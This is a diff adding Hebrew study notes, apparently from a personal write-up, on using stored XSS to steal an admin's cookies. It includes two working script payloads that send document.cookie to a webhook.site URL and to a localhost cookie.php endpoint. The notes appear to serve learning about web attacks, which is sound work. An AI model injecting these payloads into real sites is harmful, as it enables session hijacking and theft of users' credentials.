@@ -11,6 +11,23 @@
 
 ![image](https://github.com/yahav7/M/assets/74822479/8282d2fc-ccc4-4796-bc91-eb5856ba2dd8)
 
+עוד דוגמה היא שאפשר להתשמש בזה כדי לגנוב מידע לדוגמה ה COOKIE 
+אם לאדמין יש את העוגיות 
+<img width="508" height="289" alt="image" src="https://github.com/user-attachments/assets/6427498f-41ac-43ca-badf-ff979e365311" />
+
+אפשר להשתמש בפיילוד  
+`<script>document.location='https://webhook.site/22493341-c3db-43a7-85c6-4d2000637734?c='+document.cookie</script>`
+הבעיה היא שכל מי שרואה את זה יעובר לכתובת : 
+
+`https://webhook.site/22493341-c3db-43a7-85c6-4d2000637734?c=SOME_COOKIE`
+
+עוד דבר שאפשר לעשות זה  להדיר משתנה שהוא תמונה  + מאיפה זה ישאב את התוכן זה יוביל אותה תוצעה  (השגת המידע) פשוט לא יהרוס את האתר 
+`<script> var i=new Image; i.src="http://localhost/cookie.php?c="+document.cookie;</script>`
+
+<img width="784" height="389" alt="image" src="https://github.com/user-attachments/assets/62c84d1f-3d6c-4294-9a73-270769b33586" />
+
+
+
 
 ##  Reflected XSS
 אותו פיילויד ואותה תגובה ההבדל ההעיקרי שזה לא  קבוע לעומת STORED XSS כלומר מתי שעושים רענן זה נעלם. אפשר לכיוון את זה יותר בקלות למשתמש ספציפי 
